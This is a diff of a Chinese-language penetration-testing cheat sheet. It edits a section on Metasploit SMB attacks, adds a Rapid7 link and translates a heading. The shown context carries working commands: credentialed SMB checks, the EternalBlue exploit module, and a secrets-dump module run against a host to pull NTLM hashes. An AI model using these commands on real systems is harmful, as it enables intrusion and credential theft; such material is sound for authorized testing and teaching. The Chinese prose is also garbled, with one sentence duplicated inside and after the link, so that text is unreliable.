@@ -277,7 +277,7 @@ check smb://domain;user:pass@10.10.10.1/
 check cidr:/24:smb://user:pass@10.10.10.0 threads=32
 ```
 
-截至 2021 年, Metasploit 支持单个漏洞利用模块, 该模块能够针对 Windows 7、Windows 8.1、Windows 2012 R2 和 Windows 10, [Metasploit 总结](截至 2021 年, Metasploit 支持单个漏洞利用模块, 该模块能够针对 Windows 7、Windows 8.1、Windows 2012 R2 和 Windows 10, Metasploit 总结中的完整详细信息: )中的完整详细信息:
+截至 2021 年, Metasploit 支持单个漏洞利用模块, 该模块能够针对 Windows 7、Windows 8.1、Windows 2012 R2 和 Windows 10, [Metasploit 总结](https://www.rapid7.com/blog/post/2021/07/16/metasploit-wrap-up-121/)截至 2021 年, Metasploit 支持单个漏洞利用模块, 该模块能够针对 Windows 7、Windows 8.1、Windows 2012 R2 和 Windows 10, Metasploit 总结中的完整详细信息: 
 
 ```
 use exploit/windows/smb/ms17_010_eternalblue
@@ -312,7 +312,7 @@ use auxiliary/gather/windows_secrets_dump
 run smb://user:pass@192.168.123.6
 ```
 
-Dumping secrets with NTLM hashes
+通过 NTLM 导出 secrets:
 
 ```
 use auxiliary/gather/windows_secrets_dump
